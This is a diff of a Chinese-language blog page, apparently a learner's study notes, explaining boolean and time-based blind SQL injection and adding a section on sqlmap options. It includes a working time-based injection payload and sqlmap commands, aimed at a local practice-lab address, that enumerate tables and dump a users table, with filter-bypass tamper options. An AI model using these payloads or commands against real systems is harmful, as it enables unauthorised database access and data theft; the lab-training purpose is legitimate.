@@ -6,7 +6,7 @@
 <meta property="og:description" content="盲注页面没有报错回显，不知道数据库具体返回值的情况下，对数据库中的内容进行猜解，实行 SQL 注入 布尔盲注条件为真 → 页面正常展示    条件为假 → 页面异常（空白、提示错误、内容消失） 需要ascii（）length() ascii()函数,接收一个字符，返回它对应的 ASCII 十进制数字 length()获取字符串长度 通过比较ascii对应的数字大小的条件真假来获取字符 1?id&#x3D;1">
 <meta property="og:locale" content="zh_CN">
 <meta property="article:published_time" content="2026-12-05T09:14:48.000Z">
-<meta property="article:modified_time" content="2026-12-05T10:44:54.726Z">
+<meta property="article:modified_time" content="2026-12-11T01:54:26.233Z">
 <meta name="twitter:card" content="summary"><title>布尔盲注，时间盲注 - MEOW - 可爱明亮的Hexo主题</title><link rel="shortcut icon" href="/img/site-icon.png">
 <link rel="stylesheet" href="/css/style.css" id="dm-light">
 
@@ -15,10 +15,10 @@
 
 <script src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js" async></script>
 <meta name="generator" content="Hexo 8.1.2"></head><body><header><div class="top-nav" ondblclick="scrollToTop()"><div class="nav-info"><div class="nav-icon"><img id="nav-icon" src="/img/site-icon.png"/></div><div class="nav-title"><a id="nav-title" href="/" title="主页">Hexo</a></div></div><div class="nav-ribbon"><div class="top-menu-expanded"><a class="top-menu-item" href="/archives"><span>归档</span></a><a class="top-menu-item" href="/categories"><span>分类</span></a><a class="top-menu-item" href="/tags"><span>标签</span></a><a class="top-menu-item" href="/about"><span>关于</span></a></div><div id="top-menu-btn" onclick="openTopMenu()" title="打开菜单"><i class="fa-solid fa-bars fa-lg"></i></div></div></div></header><div id="top-menu-hidden"><div class="menu-hidden-content"><div class="menu-hidden-nav"><a class="menu-hidden-item" href="/archives"><i class="fa-solid fa-box-archive fa-sm"></i><span>归档</span></a><a class="menu-hidden-item" href="/categories"><i class="fa-regular fa-folder-open fa-sm"></i><span>分类</span></a><a class="menu-hidden-item" href="/tags"><i class="fa-solid fa-tags fa-sm"></i><span>标签</span></a><a class="menu-hidden-item" href="/about"><i class="fa-solid fa-paw fa-sm"></i><span>关于</span></a></div></div><div class="menu-hidden-blank" onclick="closeTopMenu()"></div></div>
-<div class="blog-info"><div class="blog-pic"><img id="blog-pic" src="/img/site-icon.png"/></div><div class="blog-title"><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i><span>MEOW</span><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i></div></div><div class="main"><div class="main-content"><article class="post"><div class="post-title"><h1><i class="fa-solid fa-paw"></i>布尔盲注，时间盲注</h1></div><div class="post-info"><div class="post-info-first-line"><div class="post-date"><i class="icon fa-regular fa-calendar-plus" title="发布日期"></i><time class="publish-time">2026-12-05</time><i class="icon fa-regular fa-calendar-check" title="更新日期"></i><time class="update-time">2026-12-05</time></div>
+<div class="blog-info"><div class="blog-pic"><img id="blog-pic" src="/img/site-icon.png"/></div><div class="blog-title"><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i><span>MEOW</span><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i></div></div><div class="main"><div class="main-content"><article class="post"><div class="post-title"><h1><i class="fa-solid fa-paw"></i>布尔盲注，时间盲注</h1></div><div class="post-info"><div class="post-info-first-line"><div class="post-date"><i class="icon fa-regular fa-calendar-plus" title="发布日期"></i><time class="publish-time">2026-12-05</time><i class="icon fa-regular fa-calendar-check" title="更新日期"></i><time class="update-time">2026-12-11</time></div>
 
 </div><div class="post-info-second-line">
-<div class="post-word-count"><i class="icon fa-solid fa-pen-to-square"></i><span>全文约0.3K字</span></div><div class="pageview-post"><i class="icon fa-regular fa-eye"></i><span id="busuanzi_container_page_pv">阅读次数: <span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner"></i></span></span></div></div></div><div class="post-content"><h1 id="盲注"><a href="#盲注" class="headerlink" title="盲注"></a>盲注</h1><p>页面没有报错回显，不知道数据库具体返回值的情况下，对数据库中的内容进行猜解，实行 SQL 注入</p>
+<div class="post-word-count"><i class="icon fa-solid fa-pen-to-square"></i><span>全文约1.2K字</span></div><div class="pageview-post"><i class="icon fa-regular fa-eye"></i><span id="busuanzi_container_page_pv">阅读次数: <span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner"></i></span></span></div></div></div><div class="post-content"><h1 id="盲注"><a href="#盲注" class="headerlink" title="盲注"></a>盲注</h1><p>页面没有报错回显，不知道数据库具体返回值的情况下，对数据库中的内容进行猜解，实行 SQL 注入</p>
 <h2 id="布尔盲注"><a href="#布尔盲注" class="headerlink" title="布尔盲注"></a>布尔盲注</h2><p>条件为真 → 页面正常展示    条件为假 → 页面异常（空白、提示错误、内容消失）</p>
 <p>需要ascii（）length()</p>
 <p>ascii()函数,接收一个字符，返回它对应的 ASCII 十进制数字</p>
@@ -32,7 +32,96 @@
 <p>需要sleep()，if()</p>
 <p>sleep()暂停指定秒数，暂停结束返回，sleep(2.5)停 2.5 秒</p>
 <p>if(条件, 条件成立执行的内容, 不成立执行的内容)</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=1&#x27; and if(ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))&gt;100,sleep(0),sleep(3))--+</span><br></pre></td></tr></table></figure></div><div class="post-end"><div class="post-prev"><a href="/2026/12/05/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" title="上一篇文章"><i class="fa-solid fa-chevron-left fa-lg"></i></a></div><div class="post-next"><a href="/2026/12/05/%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" title="下一篇文章"><i class="fa-solid fa-chevron-right fa-lg"></i></a></div></div></article><div id="post-toc"><aside class="toc-aside"><div class="toc-title"><span><i class="fa-solid fa-paw"></i>目录</span></div><div class="toc-container" id="toc-body"><ol class="toc-content"><li class="toc-content-item toc-content-level-1"><a class="toc-content-link" href="#%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.</span> <span class="toc-content-text">盲注</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%B8%83%E5%B0%94%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.1.</span> <span class="toc-content-text">布尔盲注</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%97%B6%E9%97%B4%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.2.</span> <span class="toc-content-text">时间盲注</span></a></li></ol></li></ol></div></aside><div class="toc-blank" onclick="tocToggle()"></div></div></div></div><div id="tool-bar"><div id="tool-bar-main"><div id="tool-toggle" onclick="toolToggle()" title="设置"><i class="fa-solid fa-gear"></i></div><div id="toc-toggle" onclick="tocToggle()" title="目录"><i class="fa-solid fa-list-ul"></i></div><div id="back-to-top" onclick="scrollToTop()" title="返回顶部"><i class="fa-solid fa-chevron-up"></i></div></div><div id="tool-bar-more" style="display: none;"><div id="darkmode-switch" onclick="darkmodeSwitch()" title="深色模式"><i class="fa-solid fa-circle-half-stroke"></i></div><div id="font-size-increase" onclick="fontSizeIncrease()" title="放大字体"><i class="fa-solid fa-plus"></i></div><div id="font-size-decrease" onclick="fontSizeDecrease()" title="缩小字体"><i class="fa-solid fa-minus"></i></div></div></div><footer><div class="footer-content"><div class="copyright-info"><i class="fa-regular fa-copyright fa-xs"></i><span>2026 </span></div><div class="pageview-site"><span id="busuanzi_container_site_pv">总访问量 : <span id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner"></i></span></span><span id="busuanzi_container_site_uv">总访客数 : <span id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner"></i></span></span></div></div></footer>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=1&#x27; and if(ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))&gt;100,sleep(0),sleep(3))--+</span><br></pre></td></tr></table></figure>
+
+<h1 id="sqlmap使用"><a href="#sqlmap使用" class="headerlink" title="sqlmap使用"></a>sqlmap使用</h1><p>sqlmap在D盘的tools中</p>
+<p>sqlmap开启</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">cd D:\tools\sqlmap</span><br><span class="line">python sqlmap.py -h</span><br></pre></td></tr></table></figure>
+
+<p>例：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python sqlmap.py -u &quot;http://192.168.159.1/sql/Less-9/?id=1&quot; --technique=T --time-sec=3 --batch -v 3 --flush-session -D security -T users --dump</span><br></pre></td></tr></table></figure>
+
+<h2 id="基础定位类"><a href="#基础定位类" class="headerlink" title="基础定位类"></a>基础定位类</h2><ul>
+<li><code>-u &quot;地址&quot;</code> 全称 <code>--url</code>，指定目标网址。GET 参数直接写在 url 里面，比如 <code>?id=1</code>。 注意：引号最好带上，防止特殊符号被 PowerShell 解析乱掉。</li>
+</ul>
+<h2 id="注入方式控制（盲注核心）"><a href="#注入方式控制（盲注核心）" class="headerlink" title="注入方式控制（盲注核心）"></a>注入方式控制（盲注核心）</h2><ul>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">--technique=T</span><br></pre></td></tr></table></figure>
+
+<p>technique &#x3D; 技术、手段</p>
+<p>限定注入技术：</p>
+<ul>
+<li><code>B</code>：布尔盲注</li>
+<li><code>T</code>：时间盲注</li>
+<li><code>U</code>：联合查询注入</li>
+</ul>
+</li>
+<li><p><code>E</code>：报错注入</p>
+<ul>
+<li><code>S</code>：堆叠注入 写 <code>BT</code> 就是允许布尔、时间两种。不写这个，sqlmap 会自动挨个尝试。</li>
+</ul>
+</li>
+<li><p><code>--time-sec=3</code> 只对时间盲注生效：条件为真时，数据库 sleep 几秒。 网络延迟大就改成 4、5；太小容易误判，太大跑起来很慢。</p>
+</li>
+</ul>
+<h2 id="交互、输出、调试"><a href="#交互、输出、调试" class="headerlink" title="交互、输出、调试"></a>交互、输出、调试</h2><ul>
+<li><p><code>--batch</code> batch &#x3D; 批量自动模式。sqlmap 探测过程中经常弹出询问（是否继续、是否检测别的参数），加这个就全部默认选 yes，不用人盯着回车。打靶场必加。</p>
+</li>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">-v 3</span><br></pre></td></tr></table></figure>
+
+<p>verbose，输出详细等级：</p>
+<ul>
+<li><code>-v 1</code> 默认，简洁</li>
+<li><code>-v 3</code>：打印它发送出去的 payload，学习最推荐，可以直接看到构造的盲注语句</li>
+<li><code>-v 5</code>：完整原始 HTTP 请求包</li>
+<li><code>-v 6</code>：非常多调试信息</li>
+</ul>
+</li>
+<li><p><code>--flush-session</code> 清空这个目标的本地缓存。 sqlmap 探测完一个网址会保存结果；如果你重测、换参数、换注入方式，不加这个，它直接读旧记录，不重新探测。踩坑高频点。</p>
+</li>
+</ul>
+<h2 id="指定库、表、字段（拿数据阶段）"><a href="#指定库、表、字段（拿数据阶段）" class="headerlink" title="指定库、表、字段（拿数据阶段）"></a>指定库、表、字段（拿数据阶段）</h2><p>-D security</p>
+<p><code>-D</code> &#x3D; database，指定数据库名字，后面所有查表、导出都在这个库里操作。</p>
+<p><code>-T users</code></p>
+<p><code>-T</code> &#x3D; table，指定表名</p>
+<p><code>--columns</code> </p>
+<p>查询这个表里面有哪些字段（列名）。一般顺序：先 <code>-D xxx -T xxx --columns</code>。</p>
+<p>–dump</p>
+<p>导出表里的数据，dump 就是 “转储、拖库”。导出结果会保存到 sqlmap 的 output 文件夹。</p>
+<p>–current-db</p>
+<p>不指定库，直接查询当前连接使用的数据库名。盲注第一步经常先用这个</p>
+<p>–tables</p>
+<p>搭配 <code>-D</code>，列出这个数据库里全部表</p>
+<h2 id="布尔盲注专属补充参数"><a href="#布尔盲注专属补充参数" class="headerlink" title="布尔盲注专属补充参数"></a>布尔盲注专属补充参数</h2><ul>
+<li><code>--string=&quot;You are in...........&quot;</code> 告诉 sqlmap：页面出现这段文字，代表 SQL 条件为真。 页面差异比较模糊、sqlmap 自己识别真假出错的时候，用这个修正判断。</li>
+<li><code>--not-string=&quot;xxx&quot;</code> 反过来：出现这段文字代表条件假。</li>
+</ul>
+<h2 id="其他常用辅助后缀"><a href="#其他常用辅助后缀" class="headerlink" title="其他常用辅助后缀"></a>其他常用辅助后缀</h2><ul>
+<li><code>--proxy=http://127.0.0.1:8080</code> 把所有请求转发给 Burp Suite，方便你抓包看 payload。前提 Burp 开启代理监听 8080。</li>
+<li><code>--threads=3</code> 多线程猜解，加快盲注。布尔盲注可以适度开；时间盲注不建议开大，容易时间判断混乱。</li>
+<li><code>--delay=1</code> 每发一条请求，间隔 1 秒。防止请求太快被服务器限制。</li>
+<li><code>--tamper=space2comment</code> 载荷变形脚本，用来绕过过滤，比如把空格替换成 <code>/**/</code>；多个脚本逗号分隔。</li>
+<li><code>--hex</code> 拿到的数据转十六进制输出，避免特殊字符、换行、中文导致识别失败。</li>
+</ul>
+<p>例子：</p>
+<ol>
+<li>当前库</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python sqlmap.py -u &quot;http://192.168.159.1/sql/Less-9/?id=1&quot; --technique=T --time-sec=3 --batch --current-db</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li>查表</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python sqlmap.py -u &quot;http://192.168.159.1/sql/Less-9/?id=1&quot; --technique=T --time-sec=3 --batch -D security --tables</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li>查字段</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python sqlmap.py -u &quot;http://192.168.159.1/sql/Less-9/?id=1&quot; --technique=T --time-sec=3 --batch -D security -T users --columns</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li>导出数据</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python sqlmap.py -u &quot;http://192.168.159.1/sql/Less-9/?id=1&quot; --technique=T --time-sec=3 --batch -D security -T users --dump</span><br></pre></td></tr></table></figure></div><div class="post-end"><div class="post-prev"><a href="/2026/12/05/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" title="上一篇文章"><i class="fa-solid fa-chevron-left fa-lg"></i></a></div><div class="post-next"><a href="/2026/12/05/%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" title="下一篇文章"><i class="fa-solid fa-chevron-right fa-lg"></i></a></div></div></article><div id="post-toc"><aside class="toc-aside"><div class="toc-title"><span><i class="fa-solid fa-paw"></i>目录</span></div><div class="toc-container" id="toc-body"><ol class="toc-content"><li class="toc-content-item toc-content-level-1"><a class="toc-content-link" href="#%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.</span> <span class="toc-content-text">盲注</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%B8%83%E5%B0%94%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.1.</span> <span class="toc-content-text">布尔盲注</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%97%B6%E9%97%B4%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.2.</span> <span class="toc-content-text">时间盲注</span></a></li></ol></li><li class="toc-content-item toc-content-level-1"><a class="toc-content-link" href="#sqlmap%E4%BD%BF%E7%94%A8"><span class="toc-content-number">2.</span> <span class="toc-content-text">sqlmap使用</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%9F%BA%E7%A1%80%E5%AE%9A%E4%BD%8D%E7%B1%BB"><span class="toc-content-number">2.1.</span> <span class="toc-content-text">基础定位类</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%B3%A8%E5%85%A5%E6%96%B9%E5%BC%8F%E6%8E%A7%E5%88%B6%EF%BC%88%E7%9B%B2%E6%B3%A8%E6%A0%B8%E5%BF%83%EF%BC%89"><span class="toc-content-number">2.2.</span> <span class="toc-content-text">注入方式控制（盲注核心）</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E4%BA%A4%E4%BA%92%E3%80%81%E8%BE%93%E5%87%BA%E3%80%81%E8%B0%83%E8%AF%95"><span class="toc-content-number">2.3.</span> <span class="toc-content-text">交互、输出、调试</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%8C%87%E5%AE%9A%E5%BA%93%E3%80%81%E8%A1%A8%E3%80%81%E5%AD%97%E6%AE%B5%EF%BC%88%E6%8B%BF%E6%95%B0%E6%8D%AE%E9%98%B6%E6%AE%B5%EF%BC%89"><span class="toc-content-number">2.4.</span> <span class="toc-content-text">指定库、表、字段（拿数据阶段）</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%B8%83%E5%B0%94%E7%9B%B2%E6%B3%A8%E4%B8%93%E5%B1%9E%E8%A1%A5%E5%85%85%E5%8F%82%E6%95%B0"><span class="toc-content-number">2.5.</span> <span class="toc-content-text">布尔盲注专属补充参数</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%85%B6%E4%BB%96%E5%B8%B8%E7%94%A8%E8%BE%85%E5%8A%A9%E5%90%8E%E7%BC%80"><span class="toc-content-number">2.6.</span> <span class="toc-content-text">其他常用辅助后缀</span></a></li></ol></li></ol></div></aside><div class="toc-blank" onclick="tocToggle()"></div></div></div></div><div id="tool-bar"><div id="tool-bar-main"><div id="tool-toggle" onclick="toolToggle()" title="设置"><i class="fa-solid fa-gear"></i></div><div id="toc-toggle" onclick="tocToggle()" title="目录"><i class="fa-solid fa-list-ul"></i></div><div id="back-to-top" onclick="scrollToTop()" title="返回顶部"><i class="fa-solid fa-chevron-up"></i></div></div><div id="tool-bar-more" style="display: none;"><div id="darkmode-switch" onclick="darkmodeSwitch()" title="深色模式"><i class="fa-solid fa-circle-half-stroke"></i></div><div id="font-size-increase" onclick="fontSizeIncrease()" title="放大字体"><i class="fa-solid fa-plus"></i></div><div id="font-size-decrease" onclick="fontSizeDecrease()" title="缩小字体"><i class="fa-solid fa-minus"></i></div></div></div><footer><div class="footer-content"><div class="copyright-info"><i class="fa-regular fa-copyright fa-xs"></i><span>2026 </span></div><div class="pageview-site"><span id="busuanzi_container_site_pv">总访问量 : <span id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner"></i></span></span><span id="busuanzi_container_site_uv">总访客数 : <span id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner"></i></span></span></div></div></footer>
 <script>const GLOBAL_CONFIG = {
   comment: { theme: ''}
 }
